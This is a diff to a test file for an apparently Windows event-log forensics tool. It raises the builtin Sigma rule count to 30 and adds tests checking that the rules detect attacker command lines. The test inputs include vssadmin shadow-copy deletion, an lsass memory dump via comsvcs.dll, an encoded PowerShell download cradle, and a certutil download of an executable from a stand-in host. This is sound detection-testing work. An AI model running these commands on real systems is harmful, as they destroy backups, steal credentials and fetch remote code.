@@ -83,9 +83,9 @@ test "formal expansion budget model and mutant kill" {
     assert mut_res.violated
 }
 
-test "all 18 builtin sigma rules parse cleanly" {
+test "all 30 builtin sigma rules parse cleanly" {
     let rules = load_builtin_sigma_rules()
-    assert rules.len() == 18u64
+    assert rules.len() == 30u64
 }
 
 test "sigma base64offset cidr and boolean conditions" {
@@ -439,4 +439,25 @@ test "timeline sorts sigma hits and timestamped anomalies chronologically" {
     let p2 = md.find("EVTX-TAMPER-001")?
     let p3 = md.find("Late")?
     assert p1 < p2 && p2 < p3
+}
+
+fn mk_cmd_ev(eid: u32, cmd: str) -> EvtxEvent {
+    EvtxEvent {
+        chunk_index: 0u64, file_offset: 0u64, record_id: 1u64,
+        written_filetime: 0u64, written_time: "", provenance: .Allocated,
+        event_id: eid, event_id_qualifiers: "", level: "4",
+        channel: "Microsoft-Windows-Sysmon/Operational", provider: "Sysmon",
+        computer: "WS", time_created: "", time_created_filetime: 0u64,
+        process_id: "1", thread_id: "1", keywords: "", task: "", opcode: "", security_user_id: "",
+        event_data: [KeyValue { key: "CommandLine", value: cmd.clone() }],
+        user_data: [], xml: ""
+    }
+}
+
+test "v030 regex sigma rules detect vssadmin comsvcs powershell and certutil" {
+    let rules = load_builtin_sigma_rules()
+    assert run_sigma_rules(rules.view_of(), [mk_cmd_ev(1u32, "vssadmin.exe delete shadows /all /quiet")]).len() >= 1u64
+    assert run_sigma_rules(rules.view_of(), [mk_cmd_ev(4688u32, "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 652 lsass.dmp full")]).len() >= 1u64
+    assert run_sigma_rules(rules.view_of(), [mk_cmd_ev(1u32, "powershell.exe -NoP -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA==")]).len() >= 1u64
+    assert run_sigma_rules(rules.view_of(), [mk_cmd_ev(1u32, "certutil.exe -urlcache -split -f http://x.test/a.exe a.exe")]).len() >= 1u64
 }
